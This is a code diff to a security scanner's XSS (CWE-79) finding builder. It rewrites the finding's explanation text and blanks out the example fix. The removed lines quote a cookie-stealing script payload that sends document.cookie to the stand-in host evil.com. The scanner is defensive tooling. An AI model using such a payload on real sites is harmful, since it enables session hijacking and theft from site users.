@@ -82,14 +82,13 @@ def _make_finding(endpoint: str, file_path: str, line: int, code: str, variable:
         code_snippet=code,
         explanation=(
             f"Variable '{variable}' appears to contain user input that is "
-            f"included in HTML output without escaping ({context}). "
-            f"An attacker can inject '<script>document.location="
-            f"\"http://evil.com/?c=\"+document.cookie</script>' to steal cookies."
+            f"used in HTML construction without proven context-specific escaping ({context}). "
+            f"Verify that this data reaches a browser execution context."
         ),
         fix_recommendation="Use context-specific output encoding and validated URL schemes; avoid inserting untrusted data into script, style, or template source.",
         rule_id="WV-XSS-HTML-CONSTRUCTION",
         fix_before=f'return f"<h1>{{{variable}}}</h1>"',
-        fix_after=f'from markupsafe import escape\nreturn f"<h1>{{escape({variable})}}</h1>"',
+        fix_after="",
         reference="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html",
         source="SAST",
         cwe="CWE-79",
